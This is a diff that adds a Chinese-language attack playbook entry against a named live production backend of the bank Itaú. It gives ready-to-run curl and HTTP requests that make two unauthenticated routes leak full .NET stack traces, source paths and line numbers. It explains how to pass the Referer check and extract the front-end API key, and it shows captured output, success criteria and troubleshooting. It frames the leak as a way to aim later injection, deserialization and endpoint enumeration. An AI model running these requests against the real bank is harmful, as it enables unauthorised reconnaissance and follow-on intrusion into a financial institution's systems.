@@ -1,0 +1,108 @@
+## 结论
+Itaú Plataforma 360i 生产后端 `backendcanal360i-api.cloud.itau.com.br` 存在同一类缺陷的多个路由：
+边缘（CloudFront/API Gateway）不做身份校验即把请求放行到应用层，应用未捕获异常后把 ASP.NET/.NET
+原始堆栈直接写回响应体（HTTP 500），向匿名请求者泄露后端分层命名空间、类/方法名、调用链，
+形态 A 还泄露生产构建的源码绝对路径与行号。
+
+本条目记录两个已实测形态（同一主机、同一机理）：
+
+| 形态 | 路由 | 需要的前置 | 实测回显 |
+|---|---|---|---|
+| A | `POST /v1/autenticacao/ciam/parceiro` | Referer + 前端公开 `x-itau-apikey` | 500 / 5991B / System.InvalidOperationException + `/src/BackendCanal.*.cs:line NN` |
+| B | `POST /v1/autorizacao/configuravel` | **仅 Referer**（零凭据、零 apikey） | 500 / 6230B / System.NullReferenceException + `BackendCanal.Infrastructure...` |
+
+## 前置条件
+- 目标 443 可达；AWS CloudFront + API Gateway 前置（响应带 `x-amz-apigw-id`）。
+- Referer 白名单：`https://canal360i.cloud.itau.com.br/`（形态 B 实测值）或 `https://www.itau.com.br/`
+  （形态 A 实测值）。**必须带尾斜杠**，缺 Referer 时返回 919B CloudFront 403。
+- 形态 B 不需要 Cookie / Authorization / Bearer / apikey。
+- 形态 A 需要 `x-itau-apikey`：从 `https://canal360i.cloud.itau.com.br/` 主 bundle 中
+  `"x-itau-apikey":"<UUID>"` 提取（与 client_id 同源；随发版轮换，不要复用旧值，本条不落原值）。
+- 本机有系统代理/fake-ip 时 curl 必须加 `--noproxy '*'`（python 用 `requests.Session().trust_env=False`），
+  否则代理错误页会造成假 200/假 500 —— 本类第一误报源。
+
+## 形态 B：零凭据（推荐先打）
+```http
+POST /v1/autorizacao/configuravel HTTP/1.1
+Host: backendcanal360i-api.cloud.itau.com.br
+Referer: https://canal360i.cloud.itau.com.br/
+Content-Type: application/json
+
+{}
+```
+```bash
+curl -sS --noproxy '*' -D h.txt -o b.txt -w '%{http_code} %{size_download}\n' \
+  -X POST 'https://backendcanal360i-api.cloud.itau.com.br/v1/autorizacao/configuravel' \
+  -H 'Referer: https://canal360i.cloud.itau.com.br/' \
+  -H 'content-type: application/json' -d '{}'
+```
+实测回显：
+```
+HTTP/1.1 500
+Content-Type: application/json
+Content-Length: 6230
+{"messages":[{"codigo":"500","mensagem":"System.NullReferenceException: Object reference not set to an instance of an object.\n   at BackendCanal.Infrastructure..."}]}
+```
+关键旁证：同一请求分别带 **无 Authorization / 假 Bearer / 过期 ISAM JWT / x-itau-apikey** 四种头，
+响应 md5（d03b1d5af0…）逐字节相同 ⇒ 该路由在应用层根本没有鉴权分支，不是「有鉴权但报错文案雷同」。
+
+## 形态 A：需前端 apikey
+```http
+POST /v1/autenticacao/ciam/parceiro HTTP/1.1
+Host: backendcanal360i-api.cloud.itau.com.br
+Referer: https://www.itau.com.br/
+Content-Type: application/json
+x-itau-apikey: <FRONTEND_APIKEY>
+x-itau-correlationID: 11111111-2222-3333-4444-555555555555
+
+{"client_id":"<FRONTEND_APIKEY>","grant_type":"authorization_code","code":"abc",
+ "redirect_uri":"https://canal360i.cloud.itau.com.br/redirect/callback"}
+```
+```bash
+curl -sk --noproxy '*' -D h.txt -o b.txt -X POST \
+  'https://backendcanal360i-api.cloud.itau.com.br/v1/autenticacao/ciam/parceiro' \
+  -H 'Referer: https://www.itau.com.br/' \
+  -H 'Content-Type: application/json' \
+  -H "x-itau-apikey: $AP" \
+  -H 'x-itau-correlationID: 11111111-2222-3333-4444-555555555555' \
+  --data-raw '{"client_id":"'$AP'","grant_type":"authorization_code","code":"abc","redirect_uri":"https://canal360i.cloud.itau.com.br/redirect/callback"}'
+```
+实测回显片段：
+```
+HTTP/2 500   content-length: 5991   x-amz-apigw-id: Gz8...
+System.InvalidOperationException: Sequence contains no matching element
+   at System.Linq.Enumerable.First[TSource](IEnumerable`1 source, Func`2 predicate)
+   at BackendCanal.Application.UseCases.PostCiamParceiroUseCaseAsync.Execute(CiamRequestAutenticacaoParceiro request)
+       in /src/BackendCanal.Application/UseCases/PostCiamURLUseCaseAsync.cs:line 30
+   at BackendCanal.WebApi.Controllers.AutenticacaoCiamController.PostParceiroURLAsync(...)
+       in /src/BackendCanal.WebApi/Controllers/AutenticacaoCiamController.cs:line 33
+   at BackendCanal.WebApi.Middlewares.RequestLoggingMiddleware.Invoke(HttpContext context)
+       in /src/BackendCanal.WebApi/Middlewares/RequestLoggingMiddleware.cs:line 22
+```
+换 7 个不同公开 client_id 均返回同一 5991B 堆栈 ⇒ 与参数取值无关，稳定可复现。
+
+## 判据
+1. HTTP 500 且 body 约 6KB（5.9~6.3KB）；
+2. body 出现 `System.*Exception` 完整堆栈；
+3. 出现命名空间 `BackendCanal.WebApi` / `BackendCanal.Application` / `BackendCanal.Infrastructure`、
+   控制器/用例/中间件方法名；
+4. 响应头有 `x-amz-apigw-id`（证明请求穿透边缘到应用层）。
+
+## 阴性对照（排除「边缘兜底伪堆栈」，必做）
+```
+随机不存在路径，带假 Bearer → 401/403，114~161B，x-amzn-errortype: MissingAuthenticationTokenException
+```
+非业务路径不回堆栈 ⇒ 500 堆栈来自真实业务路由，而非全域 DeveloperException 页。
+若随机路径也回堆栈，结论须改写为「整站在开发模式」。
+
+## 价值与边界
+- 可精确还原后端框架（ASP.NET Core + WebApi/Application/Infrastructure 三层）、异常触发点行号、
+  中间件顺序，为参数形态/注入/反序列化/业务接口枚举定向。
+- 仅信息泄露，本身不读取任何业务数据；不要据此宣称「可读客户数据」。
+- 证伪条件：该路由对无凭据请求不再返回 500/堆栈（改为 401/403 或通用错误文案）。
+
+## 常见失败原因
+- Referer 缺失或少了尾斜杠 → 403 / 919（CloudFront 自定义拦截）。
+- 形态 A 的 apikey 取自旧 bundle / 已轮换 → 401/403。
+- 本机挂 HTTP 代理/fake-ip 未加 `--noproxy '*'` → 代理错误页伪造成 200/500。
+- 用 GET 调该路径 → 方法不允许，看不到堆栈。
